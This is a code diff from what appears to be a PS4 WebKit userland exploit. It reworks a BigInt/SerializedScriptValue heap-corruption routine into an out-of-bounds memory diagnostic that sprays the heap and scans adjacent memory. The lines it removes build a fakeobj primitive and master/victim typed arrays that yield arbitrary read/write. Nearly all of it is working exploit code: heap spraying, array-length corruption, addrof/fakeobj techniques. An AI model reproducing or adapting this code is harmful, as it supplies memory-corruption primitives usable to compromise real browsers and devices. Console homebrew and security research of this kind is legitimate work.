@@ -443,34 +443,51 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- BigInt SSV fakeobj ---
-    var AB_SIZE = 0x40000; // 256KB — proven to not OOM on PS4 14.04
-    var MAX_ATTEMPTS = 5;
+    // --- BigInt SSV OOB DIAGNOSTIC ---
+    // v27: Small outer array (1024 elements, 8KB butterfly in bmalloc regular heap)
+    // with large decoupled spray (65530 objects) for allocation pressure.
+    // The small butterfly stays in bmalloc's regular allocator, NOT mmap.
+    // OOB reads should hit adjacent heap objects (not zeroed mmap pages).
+    // Also tries the original 0x10000 outer array for comparison.
+
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
     var _convU32 = new Uint32Array(_convBuf);
+    function decodeBits(v) {
+      if (typeof v !== 'number') return '';
+      _convF64[0] = v;
+      return '0x' + ('00000000' + _convU32[1].toString(16)).slice(-8) +
+                    ('00000000' + _convU32[0].toString(16)).slice(-8);
+    }
 
-    function ssvCorrupt(addr) {
-      var crafted = new Array(0x10000);
-      var sprayLen = crafted.length - 3;
-      var spray = new Array(sprayLen);
+    var CONFIGS = [
+      { outerLen: 1024, label: '1K' },
+      { outerLen: 4096, label: '4K' },
+      { outerLen: 0x10000, label: '64K' },
+    ];
+    var MAX_ATTEMPTS = 6;
+    var AB_SIZE = 0x40000;
+    var SPRAY_SIZE = 65530;
 
-      var si = 0;
-      spray[si++] = BigInt(1);
-      spray[si++] = new ArrayBuffer(AB_SIZE);
-      spray[si++] = new ArrayBuffer(AB_SIZE);
-      for (; si < sprayLen; si++) spray[si] = {};
+    function ssvCorrupt(outerLen) {
+      var crafted = new Array(outerLen);
+      var spray = new Array(SPRAY_SIZE);
+
+      spray[0] = BigInt(1);
+      spray[1] = new ArrayBuffer(AB_SIZE);
+      spray[2] = new ArrayBuffer(AB_SIZE);
+      for (var si = 3; si < SPRAY_SIZE; si++) spray[si] = {};
 
       crafted[0] = spray;
       crafted[1] = {};
       crafted[2] = crafted;
-      crafted[crafted.length - 6] = -64000;
+      if (outerLen > 10) crafted[outerLen - 6] = -64000;
 
       var ab1_u32 = new Uint32Array(spray[1]);
       var ab2_u32 = new Uint32Array(spray[2]);
       for (var j = 0; j < ab1_u32.length; j += 2) {
-        ab1_u32[j] = addr.lo;
-        ab1_u32[j + 1] = addr.hi;
+        ab1_u32[j] = fake_addr.lo;
+        ab1_u32[j + 1] = fake_addr.hi;
       }
       ab2_u32.set(ab1_u32);
 
@@ -487,141 +504,101 @@ var arw = {
 
       history.replaceState(null, '');
 
-      if (corrupted.length === 0x10000) {
-        throw new Error('no-corruption');
+      if (corrupted.length === outerLen) {
+        throw new Error('no-corruption len=' + outerLen);
       }
 
       return corrupted;
     }
 
-    // --- diagnostic + exploitation loop ---
-    logger.info('Starting BigInt SSV (up to ' + MAX_ATTEMPTS + ' attempts, AB=' + (AB_SIZE/1024) + 'KB)...');
-    var fake = null;
-    var lastErr = '';
+    logger.info('Starting BigInt SSV OOB diagnostic...');
+    var oobArr = null;
     for (var attempt = 0; attempt < MAX_ATTEMPTS; attempt++) {
+      var cfg = CONFIGS[attempt % CONFIGS.length];
+      logger.info('--- attempt ' + (attempt+1) + ' outer=' + cfg.label + ' ---');
       try {
-        var corrupted = ssvCorrupt(fake_addr);
+        var corrupted = ssvCorrupt(cfg.outerLen);
         var cLen = corrupted.length;
+        var origLen = cfg.outerLen;
 
-        // Detailed diagnostics for every element type
-        var c0 = corrupted[0], c0t = typeof c0;
-        var c1 = corrupted[1], c1t = typeof c1;
-        var c2 = corrupted[2], c2t = typeof c2;
-        var c3 = corrupted[3], c3t = typeof c3;
+        logger.info('FIRED! len=0x' + cLen.toString(16) + ' (orig=0x' + origLen.toString(16) + ')');
 
-        // Decode number values as raw bits
-        function decodeBits(v) {
-          if (typeof v !== 'number') return '';
-          _convF64[0] = v;
-          return '0x' + ('00000000' + _convU32[1].toString(16)).slice(-8) +
-                        ('00000000' + _convU32[0].toString(16)).slice(-8);
+        // Check in-bounds elements
+        var c0t = typeof corrupted[0];
+        var c1t = typeof corrupted[1];
+        var c2t = typeof corrupted[2];
+        logger.info('c[0]=' + c0t + ' c[1]=' + c1t + ' c[2]=' + c2t);
+
+        // Check control value
+        if (origLen > 10) {
+          var ctrlIdx = origLen - 6;
+          var ctrl = corrupted[ctrlIdx];
+          logger.info('c[' + ctrlIdx + ']=' + ctrl);
         }
 
-        // Check control value at expected index
-        var ctrl = corrupted[0xfffa];
-        var ctrlt = typeof ctrl;
-
-        logger.info('=== ATTEMPT ' + (attempt+1) + ' ===');
-        logger.info('len=0x' + cLen.toString(16) + ' (' + cLen + ')');
-        logger.info('c[0] type=' + c0t + (c0t === 'number' ? ' bits=' + decodeBits(c0) : ''));
-        logger.info('c[1] type=' + c1t + (c1t === 'number' ? ' bits=' + decodeBits(c1) : ''));
-        logger.info('c[2] type=' + c2t + (c2t === 'number' ? ' bits=' + decodeBits(c2) : '') +
-          (c2t === 'object' && c2 !== null ? ' isArray=' + Array.isArray(c2) : ''));
-        logger.info('c[3] type=' + c3t + (c3t === 'number' ? ' bits=' + decodeBits(c3) : ''));
-        logger.info('c[0xfffa]=' + ctrl + ' type=' + ctrlt);
-
-        // Scan for objects in first 16 elements
-        var objIndices = [];
-        for (var idx = 0; idx < 16; idx++) {
+        // Scan OOB region for non-undefined values
+        var oobStart = origLen;
+        var oobEnd = Math.min(cLen, origLen + 0x2000);
+        var nonUndef = 0;
+        var firstNonUndef = -1;
+        var typeStats = {};
+        for (var idx = oobStart; idx < oobEnd; idx++) {
           var v = corrupted[idx];
-          if (v !== null && v !== undefined && typeof v === 'object') {
-            objIndices.push(idx);
+          if (v !== undefined) {
+            nonUndef++;
+            var vt = typeof v;
+            typeStats[vt] = (typeStats[vt] || 0) + 1;
+            if (firstNonUndef === -1) {
+              firstNonUndef = idx;
+              logger.info('first OOB data at [0x' + idx.toString(16) + '] type=' + vt +
+                (vt === 'number' ? ' bits=' + decodeBits(v) : '') +
+                (vt === 'object' ? ' isArr=' + Array.isArray(v) : ''));
+            }
           }
         }
-        logger.info('objects at indices: ' + (objIndices.length > 0 ? objIndices.join(',') : 'NONE'));
+        var statStr = '';
+        for (var t in typeStats) statStr += t + ':' + typeStats[t] + ' ';
+        logger.info('OOB[0x' + oobStart.toString(16) + '..0x' + oobEnd.toString(16) + ']: ' +
+          nonUndef + '/' + (oobEnd - oobStart) + ' non-undef (' + statStr.trim() + ')');
 
-        // Check a few OOB elements
-        if (cLen > 0x10000) {
-          var oob1 = corrupted[0x10000], oob1t = typeof oob1;
-          var oob2 = corrupted[0x10100], oob2t = typeof oob2;
-          var oob3 = corrupted[0x20000], oob3t = typeof oob3;
-          logger.info('OOB: [0x10000]=' + oob1t + ' [0x10100]=' + oob2t + ' [0x20000]=' + oob3t);
-          if (oob1t === 'number') logger.info('  [0x10000] bits=' + decodeBits(oob1));
+        // Sample some specific OOB offsets
+        var sampleOffsets = [0, 1, 2, 16, 32, 64, 128, 256, 512, 1024, 2048, 4096];
+        var samples = [];
+        for (var si2 = 0; si2 < sampleOffsets.length; si2++) {
+          var sIdx = oobStart + sampleOffsets[si2];
+          if (sIdx < cLen) {
+            var sv = corrupted[sIdx];
+            var svt = typeof sv;
+            if (svt !== 'undefined') {
+              samples.push('[+' + sampleOffsets[si2] + ']=' + svt);
+            }
+          }
         }
+        if (samples.length > 0) logger.info('OOB samples: ' + samples.join(' '));
 
-        // KEY DIAGNOSTIC: if c[0] is object (spray array) and c[0xfffa] is -64000,
-        // then butterfly pointer is CORRECT and only length was corrupted → OOB available
-        if (c0t === 'object' && ctrl === -64000) {
-          logger.info('BUTTERFLY INTACT — OOB exploitation possible');
-        } else if (c0t !== 'object') {
-          logger.info('BUTTERFLY CORRUPTED — c0 not object');
-        }
-
-        // If c2 is an object, try to use it as fakeobj
-        if (c2t === 'object' && c2 !== null) {
-          fake = c2;
-          logger.info('Got fakeobj at c[2]!');
+        // Keep the best result (most OOB data)
+        if (nonUndef > 0) {
+          oobArr = corrupted;
+          logger.info('HEAP OOB AVAILABLE — ' + nonUndef + ' non-undef elements!');
           break;
+        } else {
+          logger.info('OOB all undefined (mmap zeroed)');
+          corrupted = null;
         }
-
-        corrupted = null;
-        throw new Error('c2=' + c2t);
 
       } catch(e) {
-        lastErr = e.message;
-        if (lastErr !== 'c2=' + (typeof null)) {
-          logger.debug('attempt ' + (attempt+1) + ' error: ' + lastErr);
-        }
-        fake = null;
-        await new Promise(function(r) { setTimeout(r, 500); });
+        logger.debug('attempt ' + (attempt+1) + ': ' + e.message);
       }
+      await new Promise(function(r) { setTimeout(r, 500); });
     }
 
-    if (!fake) {
-      throw new Error('fakeobj FAILED after ' + MAX_ATTEMPTS + ' attempts. Last: ' + lastErr);
+    if (!oobArr) {
+      throw new Error('No OOB with heap data found after ' + MAX_ATTEMPTS + ' attempts');
     }
 
-    // --- full master/victim wiring (from wobkot userland.js) ---
-    var dummy = new Uint32Array(7);
-
-    // Cache fake structureID into OpGetByVal (read twice to avoid GC crash)
-    var results = new Array(2);
-    for (var ri = 0; ri < results.length; ri++) {
-      var arr = ri === 0 ? fake : dummy;
-      try { results[ri] = arr[6]; } catch(e) { results[ri] = undefined; }
-    }
-
-    logger.debug('fake[6]=' + results[0] + ' victim.byteLength=' + arw.victim.byteLength);
-
-    if (results[0] !== arw.victim.byteLength) {
-      logger.warn('fake[6] mismatch! Expected ' + arw.victim.byteLength + ' got ' + results[0]);
-      logger.debug('Trying to continue anyway...');
-    }
-
-    // Cache fake structureID into OpPutByVal (write twice)
-    for (var wi = 0; wi < 2; wi++) {
-      var arr2 = wi === 0 ? fake : dummy;
-      arr2[4] = master_addr.lo;
-      arr2[5] = master_addr.hi;
-    }
-
-    // Set master's m_vector to victim_addr (via victim DataView)
-    impl.make_master(victim_addr);
-
-    // Convert to WastefulTypedArray so GC doesn't free m_vector
-    void arw.master.buffer;
-
-    // Replace fake's JSCell with a valid one to prevent GC crashes
-    var dummy_addr = addrof(dummy)[0];
-    logger.debug('dummy_addr=' + dummy_addr);
-    var dummy_jscell = arw.view(dummy_addr).getBInt(0, true);
-    logger.debug('dummy_jscell=' + dummy_jscell);
-    arw.view(fake_addr).setBInt(0, dummy_jscell, true);
-
-    // Set arw.victim's length to max
-    impl.fix_victim();
-
-    logger.info('Achieved ARW !! (master/victim)');
+    // PLACEHOLDER: OOB exploitation will go here once we confirm
+    // heap data is accessible in the OOB region
+    throw new Error('OOB diagnostic complete — need exploitation code');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
